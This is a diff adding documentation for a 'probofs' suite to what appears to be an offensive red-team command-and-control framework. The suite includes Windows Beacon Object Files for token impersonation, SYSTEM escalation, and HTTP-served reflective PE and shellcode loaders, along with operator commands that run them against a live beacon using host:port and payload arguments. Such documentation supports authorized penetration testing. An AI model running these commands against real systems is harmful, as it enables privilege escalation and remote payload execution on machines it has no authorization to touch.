@@ -72,3 +72,32 @@ Chains: `gym_metasploitable_ms2_desktop_vnc` (Linux, extends the beacon
 BOF sweep) and `gym_winbox_desktop_vnc` (Windows, extends the
 CompressLoader beacon delivery). Both start with `scope add <target-ip>`
 so the whole desktop campaign stays inside the authorized scope.
+
+## probofs suite
+
+`lazyaddons/probofs.yaml` registers the Black Basalt Beacon Object Files
+pro suite for the Windows beacon. First use clones
+`https://github.com/grisuno/probofs` into `external/.exploit/probofs` and
+cross-compiles five COFF objects with `x86_64-w64-mingw32-gcc`:
+
+| Object | Capability | MITRE |
+|--------|------------|-------|
+| `probofs_getsystem` | Token manipulation, privileged parent duplication, impersonation | T1134 |
+| `probofs_sudo` | SYSTEM escalation via impersonation | T1134 |
+| `probofs_loader` | HTTP-served encrypted PE reflective loader | T1105 |
+| `probofs_loader_fluc` | Module-fluctuation loader | T1105 |
+| `probofs_shellcodeloader` | HTTP-served shellcode runner | T1055 |
+
+`scripts/stage_probofs_bofs.sh` copies the objects into the shared BOF
+catalogue. Operator flow with a live beacon:
+
+```sh
+probofs                                      # stage all five objects
+bof_catalog                                  # confirm registration
+bof_run probofs_getsystem <beacon_id> --wait 30
+bof_run probofs_loader <beacon_id> host:port,cipher.bin,key.bin --wait 40
+bof_run probofs_shellcodeloader <beacon_id> port,dll,func,host:port,shellcode.bin --wait 60
+```
+
+`bof_stage <name>` re-stages one object from the catalogue. Results land
+in the beacon record paths described above.
